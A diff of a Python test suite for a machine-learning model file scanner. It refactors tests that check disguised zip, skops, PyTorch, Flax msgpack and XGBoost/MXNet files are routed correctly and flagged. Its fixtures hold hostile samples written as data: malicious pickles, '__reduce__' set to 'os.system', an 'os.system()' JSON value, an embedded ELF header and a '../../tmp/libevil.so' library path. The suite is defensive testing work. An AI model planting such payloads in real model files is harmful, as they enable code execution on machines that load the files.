+    assert result.scanner_name == "unknown"
+    assert result.success and not result.issues
+    assert result.metadata.get("scan_outcome") is None
+    aggregate = scan_model_directory_or_file(str(path), cache_enabled=False)
+    assert determine_exit_code(aggregate) == 0
 
 
 def test_scan_file_keeps_real_msgpack_fixture_owned_by_flax_scanner(tmp_path: Path) -> None:
@@ -7259,53 +6785,28 @@ def test_scan_file_routes_large_malicious_renamed_flax_msgpack_with_later_root_t
         )
     )
 
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
+    _assert_flax_reducer_route(checkpoint, "root/__reduce__")
 
 
 @pytest.mark.parametrize("wrapped", [False, True], ids=["direct-root", "state-wrapper-root"])
-def test_scan_file_analyzes_renamed_flax_after_confirmed_root_exceeds_routing_budget(
-    tmp_path: Path,
-    wrapped: bool,
+@pytest.mark.parametrize("archived", [False, True], ids=["file", "zip"])
+def test_scan_file_analyzes_confirmed_flax_root_past_routing_budget(
+    tmp_path: Path, wrapped: bool, archived: bool
 ) -> None:
     _require_msgpack()
-
+    # These key/value pairs exceed the 4096-node probe budget before __reduce__.
     params = {f"f{i}": i for i in range(2100)}
-    checkpoint_state: dict[str, object] = {"params": params} if not wrapped else {"state": {"params": params}}
-    checkpoint_state["__reduce__"] = "os.system"
-    checkpoint = tmp_path / f"confirmed-root-{wrapped}.jpg"
-    checkpoint.write_bytes(flax_msgpack_scanner.msgpack.packb(checkpoint_state, use_bin_type=True))
-
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "flax_msgpack"
-    assert not any(check.name == "MessagePack Routing Analysis Limit" for check in result.checks)
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
-
-
-@pytest.mark.parametrize("wrapped", [False, True], ids=["direct-root", "state-wrapper-root"])
-def test_scan_file_analyzes_nested_renamed_flax_after_confirmed_root_exceeds_routing_budget(
-    tmp_path: Path,
-    wrapped: bool,
-) -> None:
-    _require_msgpack()
-
-    params = {f"f{i}": i for i in range(2100)}
-    checkpoint_state: dict[str, object] = {"params": params} if not wrapped else {"state": {"params": params}}
-    checkpoint_state["__reduce__"] = "os.system"
-    archive = tmp_path / f"confirmed-root-{wrapped}.zip"
-    _create_misnamed_zip(
-        archive,
-        {"payload.jpg": flax_msgpack_scanner.msgpack.packb(checkpoint_state, use_bin_type=True)},
-    )
-
-    result = scan_file(str(archive), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "zip"
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
+    state: dict[str, object] = {"state": {"params": params}} if wrapped else {"params": params}
+    state["__reduce__"] = "os.system"
+    payload = flax_msgpack_scanner.msgpack.packb(state, use_bin_type=True)
+    if archived:
+        archive = tmp_path / "checkpoint.zip"
+        _create_misnamed_zip(archive, {"payload.jpg": payload})
+        _assert_flax_reducer_route(archive, f"{archive}:payload.jpg root/__reduce__", owner="zip")
+    else:
+        checkpoint = tmp_path / "payload.jpg"
+        checkpoint.write_bytes(payload)
+        _assert_flax_reducer_route(checkpoint, "root/__reduce__")
 
 
 def test_scan_file_fails_closed_for_renamed_msgpack_routing_probe_limit(tmp_path: Path) -> None:
@@ -7510,18 +7011,6 @@ def test_scan_file_unreadable_standalone_jinja_result_is_not_cached(tmp_path: Pa
         assert first.metadata["scan_outcome"] == "inconclusive"
         assert second.metadata["scan_outcome"] == "inconclusive"
         assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
-
-
-def test_scan_file_still_routes_malicious_zip_with_local_header(tmp_path: Path) -> None:
-    disguised_zip = tmp_path / "payload.bin"
-    _create_misnamed_zip(disguised_zip, {"payload.pkl": _build_malicious_pickle()})
-
-    assert disguised_zip.read_bytes().startswith(b"PK\x03\x04")
-
-    result = scan_file(str(disguised_zip))
-
-    assert result.scanner_name == "zip"
-    _assert_system_pickle_detected(result, "payload.pkl")
 
 
 def test_scan_file_prefers_hdf5_and_preserves_malicious_zip_userblock(
@@ -9743,140 +9232,95 @@ def test_scan_file_detects_shadowed_duplicate_pickle_in_misleading_zip(tmp_path:
     _assert_system_pickle_detected(result, "payload.pkl")
 
 
-def test_scan_file_detects_malicious_payload_in_skops_via_zip_pipeline(tmp_path: Path) -> None:
-    skops_archive = tmp_path / "payload.skops"
-    _create_misnamed_zip(skops_archive, {"payload.pkl": _build_malicious_pickle()})
-
-    result = scan_file(str(skops_archive))
-
-    assert result.scanner_name == "skops"
-    assert any("payload.pkl" in (issue.location or "") for issue in result.issues)
-
-
-def test_scan_file_routes_misnamed_skops_archive_by_schema_content(tmp_path: Path) -> None:
-    disguised_skops = tmp_path / "payload.jpg"
-    _create_misnamed_zip(
-        disguised_skops,
-        {
-            "schema.json": json.dumps(
-                {
-                    "__class__": "Pipeline",
-                    "__module__": "sklearn.pipeline",
-                    "__loader__": "ObjectNode",
-                    "_skops_version": "0.11.0",
-                    "content": {},
-                }
-            ).encode("utf-8"),
-            "payload.pkl": _build_malicious_pickle(),
-        },
-    )
-
-    result = scan_file(str(disguised_skops))
-
-    assert result.scanner_name == "skops"
-    assert any("payload.pkl" in (issue.location or "") for issue in result.issues)
-
-
-def test_scan_file_routes_misnamed_skops_archive_by_bare_schema_content(tmp_path: Path) -> None:
-    disguised_skops = tmp_path / "payload-no-ext-schema.jpg"
-    _create_misnamed_zip(
-        disguised_skops,
-        {
-            "nested/schema": json.dumps(
-                {
-                    "__class__": "Pipeline",
-                    "__module__": "sklearn.pipeline",
-                    "__loader__": "ObjectNode",
-                    "_skops_version": "0.11.0",
-                    "content": {},
-                }
-            ).encode("utf-8"),
-            "payload.pkl": _build_malicious_pickle(),
-        },
-    )
-
-    result = scan_file(str(disguised_skops))
-
-    assert result.scanner_name == "skops"
-    _assert_system_pickle_detected(result, "payload.pkl")
-
-
-def test_scan_file_does_not_route_nested_bare_schema_near_match_to_skops(tmp_path: Path) -> None:
-    _assert_generic_zip_schema_near_match(tmp_path, ("nested-schema-near-match.jpg"), ("nested/schema"))
-
-
-def test_scan_file_does_not_route_near_match_schema_zip_to_skops(tmp_path: Path) -> None:
-    _assert_generic_zip_schema_near_match(tmp_path, ("schema.jpg"), ("schema.json"))
-
-
-def test_scan_file_routes_oversized_misnamed_skops_schema_to_skops(tmp_path: Path) -> None:
-    disguised_skops = tmp_path / "oversized-schema.jpg"
-    schema = {
+def _skops_schema(version: str | None = None) -> bytes:
+    schema: dict[str, Any] = {
         "__class__": "Pipeline",
         "__module__": "sklearn.pipeline",
         "__loader__": "ObjectNode",
-        "_skops_version": "0.11.0",
         "content": {},
-        "padding": "x" * (4 * 1024 * 1024),
     }
-    _create_misnamed_zip(
-        disguised_skops,
-        {
-            "schema.json": json.dumps(schema).encode("utf-8"),
-            "payload.pkl": _build_malicious_pickle(),
-        },
-    )
+    if version is not None:
+        schema["_skops_version"] = version
+    return json.dumps(schema).encode()
 
-    result = scan_file(str(disguised_skops))
+
+@pytest.mark.parametrize("member", [None, "schema.json", "nested/schema"])
+def test_skops_routes_report_the_nested_pickle(tmp_path: Path, member: str | None) -> None:
+    archive = tmp_path / ("payload.skops" if member is None else "payload.jpg")
+    entries = {member: _skops_schema("0.11.0")} if member is not None else {}
+    entries["payload.pkl"] = _build_malicious_pickle()
+    _create_misnamed_zip(archive, entries)
+
+    _assert_skops_pickle_finding(archive)
+
+
+def test_oversized_schema_keeps_skops_inspection(tmp_path: Path) -> None:
+    # Without a version this is a generic ZIP below the 4 MiB schema read limit.
+    archive = tmp_path / "oversized-schema.jpg"
+    schema = _skops_schema().ljust(4 * 1024 * 1024 + 1)
+    _create_misnamed_zip(archive, {"schema.json": schema, "payload.pkl": _build_malicious_pickle()})
+
+    _assert_skops_pickle_finding(archive)
+
+
+def _assert_skops_pickle_finding(archive: Path) -> None:
+    result = scan_file(str(archive))
 
     assert result.scanner_name == "skops"
-    assert any("payload.pkl" in (issue.location or "") for issue in result.issues)
-
-
-def test_scan_file_handles_encrypted_skops_schema_without_routing_crash(tmp_path: Path) -> None:
-    disguised_zip = tmp_path / "encrypted-schema.jpg"
-    _create_misnamed_zip(
-        disguised_zip,
-        {
-            "schema.json": json.dumps(
-                {
-                    "__class__": "Pipeline",
-                    "__module__": "sklearn.pipeline",
-                    "__loader__": "ObjectNode",
-                    "_skops_version": "0.12.0",
-                    "content": {},
-                }
-            ).encode("utf-8"),
-        },
+    assert any(
+        issue.rule_code == "S201"
+        and issue.severity == IssueSeverity.CRITICAL
+        and issue.details.get("associated_global") in _SYSTEM_GLOBAL_NAMES
+        and issue.details.get("zip_entry") == "payload.pkl"
+        and issue.location == f"{archive}:payload.pkl"
+        for issue in result.issues
     )
-    _mark_zip_entries_encrypted(disguised_zip)
 
-    result = scan_file(str(disguised_zip))
+
+@pytest.mark.parametrize("member", ["schema.json", "nested/schema"])
+def test_unversioned_skops_schema_is_a_generic_zip(tmp_path: Path, member: str) -> None:
+    archive = tmp_path / "schema.jpg"
+    _create_misnamed_zip(archive, {member: _skops_schema()})
+
+    result = scan_file(str(archive))
 
     assert result.scanner_name == "zip"
-    assert any("encrypted" in check.message.lower() for check in result.checks)
+    assert result.success
+    assert not result.issues
+    assert not any("CVE-2025-" in check.name for check in result.checks)
+
+
+def test_encrypted_skops_schema_reports_incomplete_zip_entry(tmp_path: Path) -> None:
+    archive = tmp_path / "encrypted-schema.jpg"
+    _create_misnamed_zip(archive, {"schema.json": _skops_schema("0.12.0")})
+    _mark_zip_entries_encrypted(archive)
+
+    result = scan_file(str(archive))
+
+    assert result.scanner_name == "zip"
+    assert not result.success
+    assert any(
+        check.rule_code == "S902"
+        and check.status == CheckStatus.FAILED
+        and check.location == f"{archive}:schema.json"
+        and check.details.get("analysis_incomplete") is True
+        and "encrypted" in check.message.lower()
+        for check in result.checks
+    )
 
 
 def test_scan_file_scans_clean_skops_without_nested_false_positives(tmp_path: Path) -> None:
-    skops_archive = tmp_path / "clean.skops"
+    archive = tmp_path / "clean.skops"
     _create_misnamed_zip(
-        skops_archive,
+        archive,
         {
-            "schema.json": json.dumps(
-                {
-                    "__class__": "Pipeline",
-                    "__module__": "sklearn.pipeline",
-                    "__loader__": "ObjectNode",
-                    "_skops_version": "0.12.0",
-                    "content": {},
-                }
-            ).encode("utf-8"),
+            "schema.json": _skops_schema("0.12.0"),
             "metadata.json": b'{"name": "clean_model"}',
             "weights.bin": b"model weights",
         },
     )
 
-    result = scan_file(str(skops_archive))
+    result = scan_file(str(archive))
 
     assert result.scanner_name == "skops"
     assert result.success
@@ -10340,77 +9784,42 @@ def test_scan_file_routes_config_only_keras_by_suffix(tmp_path: Path) -> None:
     assert result.success
 
 
-def test_scan_file_routes_misnamed_pytorch_zip_by_content(tmp_path: Path) -> None:
-    disguised_torch = tmp_path / "model.jpg"
-    _create_misnamed_zip(
-        disguised_torch,
-        {
-            "data.pkl": _build_malicious_pickle(),
-            "version": b"1.6",
-        },
-    )
-
-    result = scan_file(str(disguised_torch))
-
-    assert result.scanner_name == "pytorch_zip"
-    assert any("data.pkl" in (issue.location or "") for issue in result.issues)
-
-
+@pytest.mark.parametrize("prefix", ["", "archive/"], ids=["root", "prefixed"])
 @pytest.mark.parametrize(
-    ("pickle_member", "storage_member"),
-    [("data.pkl", "data/0"), ("archive/data.pkl", "archive/data/0")],
-)
-def test_scan_file_routes_misnamed_pytorch_zip_with_storage_but_no_metadata(
-    tmp_path: Path,
-    pickle_member: str,
-    storage_member: str,
-) -> None:
-    disguised_torch = tmp_path / f"metadata-stripped-{pickle_member.replace('/', '-')}.jpg"
-    _create_misnamed_zip(
-        disguised_torch,
-        {
-            pickle_member: _build_malicious_pickle(),
-            storage_member: b"tensor-storage",
-        },
-    )
-
-    result = scan_file(str(disguised_torch))
-
-    assert result.scanner_name == "pytorch_zip"
-    assert any(pickle_member in (issue.location or "") for issue in result.issues)
-
-
-@pytest.mark.parametrize(
-    ("pickle_member", "near_storage_member"),
+    ("companion", "owner"),
     [
-        ("data.pkl", "data/readme.txt"),
-        ("data.pkl", "data/0abc"),
-        ("data.pkl", "data/weights.v2"),
-        ("data.pkl", "data/0/readme.txt"),
-        ("archive/data.pkl", "archive/data/readme.txt"),
-        ("archive/data.pkl", "archive/data/0abc"),
-        ("archive/data.pkl", "archive/data/weights.v2"),
-        ("archive/data.pkl", "archive/data/0/readme.txt"),
+        ("version", "pytorch_zip"),
+        ("data/0", "pytorch_zip"),
+        ("data/readme.txt", "zip"),
+        ("data/0abc", "zip"),
+        ("data/weights.v2", "zip"),
+        ("data/0/readme.txt", "zip"),
+        ("data/\uff10", "zip"),
+        ("unrelated/data/0", "zip"),
     ],
 )
-def test_scan_file_does_not_route_generic_data_directory_to_pytorch_zip(
-    tmp_path: Path,
-    pickle_member: str,
-    near_storage_member: str,
+def test_pytorch_zip_requires_sibling_metadata_or_ascii_storage(
+    tmp_path: Path, prefix: str, companion: str, owner: str
 ) -> None:
-    disguised_zip = tmp_path / f"generic-data-dir-{pickle_member.replace('/', '-')}.jpg"
-    _create_misnamed_zip(
-        disguised_zip,
-        {
-            pickle_member: _build_malicious_pickle(),
-            near_storage_member: b"not tensor storage",
-        },
-    )
+    path = tmp_path / "weights.jpg"
+    member = prefix + "data.pkl"
+    content = b"1.6" if companion == "version" else b"tensor-storage"
+    _create_misnamed_zip(path, {member: _build_malicious_pickle(), prefix + companion: content})
 
-    result = scan_file(str(disguised_zip))
+    result = scan_file(str(path))
 
-    assert result.scanner_name == "zip"
-    _assert_system_pickle_detected(result, pickle_member)
+    assert result.scanner_name == owner
+    if owner == "zip":
+        _assert_system_pickle_detected(result, member)
+    else:
+        assert any(
+            i.rule_code == "S201"
+            and i.severity == IssueSeverity.CRITICAL
+            and i.details.get("associated_global") in _SYSTEM_GLOBAL_NAMES
+            and i.details.get("pickle_filename") == member
+            and (i.location or "").startswith(f"{path}:{member}")
+            for i in result.issues
+        )
 
 
 @pytest.mark.parametrize("suffix", [".pt", ".pth", ".ckpt", ".bin", ".pkl"])
@@ -11246,11 +10655,15 @@ def test_scan_file_preflights_over_entry_executorch_archive_before_specialized_r
     )
 
 
-def test_preferred_scanner_does_not_route_generic_zip_bin_to_pickle(tmp_path: Path) -> None:
-    model_path = tmp_path / "weights.bin"
-    _create_misnamed_zip(model_path, {"metadata.txt": b"not a pickle"})
+def test_generic_zip_bin_without_pickle_keeps_archive_scanning(tmp_path: Path) -> None:
+    archive = tmp_path / "weights.bin"
+    _create_misnamed_zip(archive, {"metadata.txt": b"not a pickle"})
 
-    assert core_module._select_preferred_scanner_id(str(model_path), "zip", ".bin") == "zip"
+    result = scan_file(str(archive))
+
+    assert result.scanner_name == "zip"
+    assert result.success
+    assert not any(issue.severity == IssueSeverity.CRITICAL for issue in result.issues)
 
 
 def test_scan_file_routes_misnamed_executorch_archive_by_content(tmp_path: Path) -> None:
@@ -11271,12 +10684,16 @@ def test_scan_file_routes_misnamed_executorch_archive_by_content(tmp_path: Path)
     assert any(issue.rule_code == "S104" and "evil.py" in (issue.location or "") for issue in result.issues)
 
 
-def test_scan_file_does_not_route_non_pytorch_zip_with_generic_pickle(tmp_path: Path) -> None:
-    _assert_generic_zip_pickle_routing(tmp_path, ("weights.jpg"), ("weights.pkl"), (b"1.0"))
+@pytest.mark.parametrize(("member", "version"), [("weights.pkl", b"1.0"), ("bytecode.pkl", b"dev")])
+def test_versioned_zip_near_matches_stay_generic(tmp_path: Path, member: str, version: bytes) -> None:
+    path = tmp_path / "weights.jpg"
+    _create_misnamed_zip(path, {member: pickle.dumps({"weights": [1, 2, 3]}), "version": version})
 
+    result = scan_file(str(path))
 
-def test_scan_file_does_not_route_near_match_executorch_zip_without_numeric_version(tmp_path: Path) -> None:
-    _assert_generic_zip_pickle_routing(tmp_path, ("bytecode.jpg"), ("bytecode.pkl"), (b"dev"))
+    assert result.scanner_name == "zip"
+    assert result.success
+    assert not result.issues
 
 
 def test_scan_file_does_not_route_generic_data_pickle_without_pytorch_metadata(tmp_path: Path) -> None:
@@ -11451,21 +10868,10 @@ def test_tensorflow_inconclusive_safetensors_overlap_fails_closed_without_hashin
 
 
 def test_valid_safetensors_framing_precedes_ambiguous_tensorflow_probe(tmp_path: Path) -> None:
-    payload = tmp_path / "tensorflow-prefix-safetensors.unknown"
-    header_length = int.from_bytes(bytes([0x08, 0x01, 0x79, 0, 0, 0, 0, 0]), "little")
-    metadata = json.dumps(
-        {"t": {"dtype": "U8", "shape": [1], "data_offsets": [0, 1]}},
-        separators=(",", ":"),
-    ).encode()
-    payload.write_bytes(struct.pack("<Q", header_length) + metadata + (b" " * (header_length - len(metadata))) + b"X")
-
-    _assert_file_format_routes(payload, "safetensors")
-
-    result = scan_file(str(payload), config={"cache_enabled": False})
-
-    assert result.scanner_name == "safetensors"
-    assert result.success is True
-    assert not result.issues
+    path = tmp_path / "tensorflow-prefix.unknown"
+    # 0A 06 starts a length-delimited protobuf field. The padded header exhausts the field budget.
+    _write_padded_safetensors(path, 0x01060A, b"X")
+    _assert_clean_safetensors(path)
 
 
 def test_scan_file_routes_misnamed_gguf_by_header(tmp_path: Path) -> None:
@@ -11705,10 +11111,19 @@ def test_scan_file_generic_json_hint_before_value_budget_resolves_later_mxnet_st
     assert any(issue.details.get("attribute") == "library" for issue in result.issues)
 
 
-def test_scan_file_generic_array_heads_before_value_budget_without_mxnet_structure_uses_existing_owner(
-    tmp_path: Path,
+@pytest.mark.parametrize("heads", ["main", ["classification"]], ids=["scalar", "labels"])
+def test_generic_heads_with_many_values_keep_manifest_owner(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, heads: str | list[str]
 ) -> None:
-    _assert_generic_json_existing_owner(tmp_path, ('{"heads":["classification"],"padding":['))
+    monkeypatch.setattr(file_detection, "_MXNET_SYMBOL_PREFIX_MAX_VALUES", 32)
+    path = tmp_path / "config.json"
+    path.write_text(json.dumps({"heads": heads, "padding": [0] * 33}), encoding="utf-8")
+
+    result = scan_file(str(path))
+
+    assert result.scanner_name == "manifest"
+    assert result.success
+    assert "mxnet_symbol_routing_incomplete" not in result.metadata.get("scan_outcome_reasons", [])
 
 
 def test_scan_file_canonical_mxnet_symbol_preserves_xgboost_overlap_analysis(tmp_path: Path) -> None:
@@ -11956,7 +11371,10 @@ def test_scan_file_routes_xgboost_json_with_markers_after_mxnet_probe_budget(
         encoding="utf-8",
     )
 
-    _assert_xgboost_json_pattern(model_path)
+    result = scan_file(str(model_path), config={"cache_enabled": False})
+    assert result.scanner_name == "xgboost"
+    assert not result.metadata.get("scan_outcome_reasons")
+    _assert_xgboost_system_call(result, model_path)
 
 
 def test_scan_file_fails_closed_for_xgboost_mxnet_json_overlap(
@@ -11982,42 +11400,61 @@ def test_scan_file_fails_closed_for_xgboost_mxnet_json_overlap(
     assert any(issue.details.get("attribute") == "library" for issue in result.issues)
 
 
-def test_scan_file_xgboost_owned_params_preserves_raw_signature_findings(tmp_path: Path) -> None:
-    model_path = tmp_path / "polyglot-0000.params"
-    model_path.write_bytes(
+@pytest.mark.parametrize("tail", [b"}", b',"nodes":[]}'], ids=["plain", "shadowed"])
+def test_xgboost_params_overlap_retains_elf_offset(tmp_path: Path, tail: bytes) -> None:
+    path = tmp_path / "polyglot-0000.params"
+    data = (
         b'{"version":[1,7,4],"learner":{"gradient_booster":{}},'
         b'"nodes":[{"op":"null","name":"data"}],"arg_nodes":[0],"heads":[[0,0,0]],'
-        b'"metadata":"\x7fELF"}'
+        b'"metadata":"\x7fELF"' + tail
+    )
+    path.write_bytes(data)
+
+    result = scan_file(str(path), config={"cache_enabled": False})
+
+    assert result.scanner_name == "xgboost"
+    assert not result.success
+    assert "xgboost_mxnet_symbol_overlap" in result.metadata["scan_outcome_reasons"]
+    offset = data.index(b"\x7fELF")
+    assert any(
+        i.rule_code == "S502"
+        and i.severity == IssueSeverity.WARNING
+        and i.details.get("signature_hex") == "7f454c46"
+        and i.details.get("offset") == offset
+        and i.location == f"{path} (offset: {offset})"
+        for i in result.issues
     )
 
-    _assert_xgboost_params_signature(model_path)
 
-
-def test_scan_file_xgboost_owned_shadowed_params_preserves_raw_signature_findings(tmp_path: Path) -> None:
-    model_path = tmp_path / "polyglot-0000.params"
-    model_path.write_bytes(
-        b'{"version":[1,7,4],"learner":{"gradient_booster":{}},'
-        b'"nodes":[{"op":"null","name":"data"}],"arg_nodes":[0],"heads":[[0,0,0]],'
-        b'"metadata":"\x7fELF","nodes":[]}'
+def _assert_xgboost_system_call(result: ScanResult | ModelAuditResultModel, path: Path) -> None:
+    assert any(
+        issue.severity == IssueSeverity.CRITICAL
+        and issue.details.get("description") == "System call in JSON"
+        and issue.location == str(path)
+        for issue in result.issues
     )
 
-    _assert_xgboost_params_signature(model_path)
 
-
-def test_scan_file_runs_xgboost_checks_for_conclusive_mxnet_json_overlap(tmp_path: Path) -> None:
-    model_path = tmp_path / "polyglot.json"
-    model_path.write_text(
+@pytest.mark.parametrize("suffix", [".json", ".jpg", ".params", ".meta"])
+def test_xgboost_mxnet_overlap_preserves_system_call(tmp_path: Path, suffix: str) -> None:
+    path = tmp_path / f"polyglot{suffix}"
+    path.write_text(
         '{"version":[1,7,4],"learner":{"gradient_booster":{},"malicious_code":"os.system()"},'
         '"nodes":[{"op":"null","name":"data"}],"arg_nodes":[0],"heads":[[0,0,0]]}',
         encoding="utf-8",
     )
 
-    result = scan_file(str(model_path))
-
+    result = scan_file(str(path))
     assert result.scanner_name == "xgboost"
-    assert result.success is False
+    assert not result.success
     assert "xgboost_mxnet_symbol_overlap" in result.metadata["scan_outcome_reasons"]
-    assert any("Suspicious pattern detected: System call in JSON" in issue.message for issue in result.issues)
+    _assert_xgboost_system_call(result, path)
+
+    if suffix == ".json":
+        aggregate = scan_model_directory_or_file(str(path), cache_enabled=False)
+        assert core_module.determine_exit_code(aggregate) == 1
+        assert "xgboost_mxnet_symbol_overlap" in aggregate.file_metadata[str(path)]["scan_outcome_reasons"]
+        _assert_xgboost_system_call(aggregate, path)
 
 
 def test_scan_file_syntactically_malformed_renamed_mxnet_xgboost_overlap_fails_closed(tmp_path: Path) -> None:
@@ -12029,13 +11466,13 @@ def test_scan_file_syntactically_malformed_renamed_mxnet_xgboost_overlap_fails_c
     )
 
     result = scan_file(str(model_path), config={"cache_enabled": False})
-    aggregate = scan_model_directory_or_file(str(model_path), cache_scan_results=False)
+    aggregate = scan_model_directory_or_file(str(model_path), cache_enabled=False)
 
     assert result.scanner_name == "xgboost"
     assert result.success is False
     assert "xgboost_json_parse_failed" in result.metadata["scan_outcome_reasons"]
     assert aggregate.success is False
-    assert core_module.determine_exit_code(aggregate) != 0
+    assert core_module.determine_exit_code(aggregate) == 2
 
 
 @pytest.mark.parametrize("suffix", ["@}", ""])
@@ -12071,22 +11508,10 @@ def test_scan_file_xgboost_only_malformed_overlap_is_exit2_and_not_cached(tmp_pa
     cache_dir = tmp_path / "cache"
 
     with IsolatedCacheManager(reset_cache_manager):
-        first = scan_model_directory_or_file(
-            str(model_path),
-            scanners=["xgboost"],
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-        )
-        second = scan_model_directory_or_file(
-            str(model_path),
-            scanners=["xgboost"],
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-        )
-
-        for aggregate in (first, second):
+        for _ in range(2):
+            aggregate = scan_model_directory_or_file(
+                str(model_path), scanners=["xgboost"], **_scan_cache_config(cache_dir)
+            )
             metadata = aggregate.file_metadata[str(model_path)]
             assert aggregate.success is False
             assert metadata["scan_outcome"] == "inconclusive"
@@ -12109,10 +11534,17 @@ def test_scan_file_runs_xgboost_checks_for_bounded_probable_malformed_mxnet_over
         encoding="utf-8",
     )
 
-    _assert_xgboost_json_pattern(model_path)
+    result = scan_file(str(model_path), config={"cache_enabled": False})
+    assert result.scanner_name == "xgboost"
+    assert set(result.metadata["scan_outcome_reasons"]) == {
+        "xgboost_json_structure_invalid",
+        "xgboost_mxnet_symbol_overlap",
+    }
+    _assert_xgboost_system_call(result, model_path)
 
 
-def test_scan_file_fails_closed_for_xgboost_shadowed_mxnet_nodes(tmp_path: Path) -> None:
+@pytest.mark.parametrize("selected", [False, True], ids=["default", "xgboost-only"])
+def test_xgboost_reports_shadowed_mxnet_nodes_even_when_selected(tmp_path: Path, selected: bool) -> None:
     model_path = tmp_path / "polyglot.json"
     model_path.write_text(
         '{"version":[1,7,4],"learner":{"gradient_booster":{}},'
@@ -12121,33 +11553,18 @@ def test_scan_file_fails_closed_for_xgboost_shadowed_mxnet_nodes(tmp_path: Path)
         encoding="utf-8",
     )
 
-    result = scan_file(str(model_path), config={"cache_scan_results": False})
+    config: dict[str, Any] = {"cache_enabled": False}
+    if selected:
+        config["scanners"] = ["xgboost"]
+    result = scan_file(str(model_path), config=config)
 
     assert result.scanner_name == "xgboost"
     assert result.success is False
     assert "xgboost_mxnet_symbol_overlap" in result.metadata["scan_outcome_reasons"]
     assert any(
-        check.name == "XGBoost / MXNet JSON Routing" and check.details.get("duplicate_root_keys") == ["nodes"]
-        for check in result.checks
-    )
-
-
-def test_scan_file_xgboost_only_fails_closed_for_shadowed_mxnet_nodes(tmp_path: Path) -> None:
-    model_path = tmp_path / "polyglot.json"
-    model_path.write_text(
-        '{"version":[1,7,4],"learner":{"gradient_booster":{}},'
-        '"nodes":[{"op":"Custom","name":"load","attrs":{"library":"../../tmp/libevil.so"}}],'
-        '"arg_nodes":[0],"heads":[[0,0,0]],"nodes":[]}',
-        encoding="utf-8",
-    )
-
-    result = scan_file(str(model_path), config={"scanners": ["xgboost"], "cache_enabled": False})
-
-    assert result.scanner_name == "xgboost"
-    assert result.success is False
-    assert "xgboost_mxnet_symbol_overlap" in result.metadata["scan_outcome_reasons"]
-    assert any(
-        check.name == "XGBoost / MXNet JSON Routing" and check.details.get("duplicate_root_keys") == ["nodes"]
+        check.status == CheckStatus.FAILED
+        and check.details.get("analysis_incomplete") is True
+        and check.details.get("duplicate_root_keys") == ["nodes"]
         for check in result.checks
     )
 
@@ -12215,27 +11632,17 @@ def test_scan_file_xgboost_only_overlap_is_clean_and_cached(tmp_path: Path) -> N
     cache_dir = tmp_path / "cache"
 
     with IsolatedCacheManager(reset_cache_manager):
-        first = scan_model_directory_or_file(
-            str(model_path),
-            scanners=["xgboost"],
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-        )
-        second = scan_model_directory_or_file(
-            str(model_path),
-            scanners=["xgboost"],
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-        )
-
-        for aggregate in (first, second):
+        for _ in range(2):
+            aggregate = scan_model_directory_or_file(
+                str(model_path), scanners=["xgboost"], **_scan_cache_config(cache_dir)
+            )
             metadata = aggregate.file_metadata[str(model_path)]
             assert aggregate.success is True
             assert "xgboost_mxnet_symbol_overlap" not in metadata.get("scan_outcome_reasons", [])
             assert core_module.determine_exit_code(aggregate) == 0
-        assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] > 0
+        stats = get_cache_manager(str(cache_dir), enabled=True).get_stats()
+        assert stats["total_entries"] > 0
+        assert stats["cache_hits"] > 0
 
 
 @pytest.mark.parametrize("version", ["[1,7,4]", '"malformed"'])
@@ -12259,22 +11666,10 @@ def test_scan_file_xgboost_only_oversized_renamed_overlap_is_not_clean_or_cached
     assert "max_file_read_size_exceeded" in direct.metadata["scan_outcome_reasons"]
 
     with IsolatedCacheManager(reset_cache_manager):
-        first = scan_model_directory_or_file(
-            str(model_path),
-            scanners=["xgboost"],
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-        )
-        second = scan_model_directory_or_file(
-            str(model_path),
-            scanners=["xgboost"],
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-        )
-
-        for aggregate in (first, second):
+        for _ in range(2):
+            aggregate = scan_model_directory_or_file(
+                str(model_path), scanners=["xgboost"], **_scan_cache_config(cache_dir)
+            )
             metadata = aggregate.file_metadata[str(model_path)]
             assert metadata["scan_outcome"] == "inconclusive"
             assert "max_file_read_size_exceeded" in metadata["scan_outcome_reasons"]
@@ -12332,22 +11727,6 @@ def test_scan_file_inconclusive_params_routing_honors_excluded_mxnet(tmp_path: P
     )
 
 
-def test_scan_file_xgboost_mxnet_overlap_with_security_finding_is_exit1(tmp_path: Path) -> None:
-    model_path = tmp_path / "malicious-polyglot.json"
-    model_path.write_text(
-        '{"version":[1,7,4],"learner":{"gradient_booster":{},"malicious_code":"os.system()"},'
-        '"nodes":[{"op":"null","name":"data"}],"arg_nodes":[0],"heads":[[0,0,0]]}',
-        encoding="utf-8",
-    )
-
-    aggregate = scan_model_directory_or_file(str(model_path), cache_scan_results=False)
-    metadata = aggregate.file_metadata[str(model_path)]
-
-    assert core_module.determine_exit_code(aggregate) == 1
-    assert "xgboost_mxnet_symbol_overlap" in metadata["scan_outcome_reasons"]
-    assert any("Suspicious pattern detected: System call in JSON" in issue.message for issue in aggregate.issues)
-
-
 def test_scan_file_xgboost_mxnet_overlap_is_exit2_and_not_cached(tmp_path: Path) -> None:
     model_path = tmp_path / "polyglot.json"
     model_path.write_text(
@@ -12358,20 +11737,8 @@ def test_scan_file_xgboost_mxnet_overlap_is_exit2_and_not_cached(tmp_path: Path)
     cache_dir = tmp_path / "cache"
 
     with IsolatedCacheManager(reset_cache_manager):
-        first = scan_model_directory_or_file(
-            str(model_path),
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-        )
-        second = scan_model_directory_or_file(
-            str(model_path),
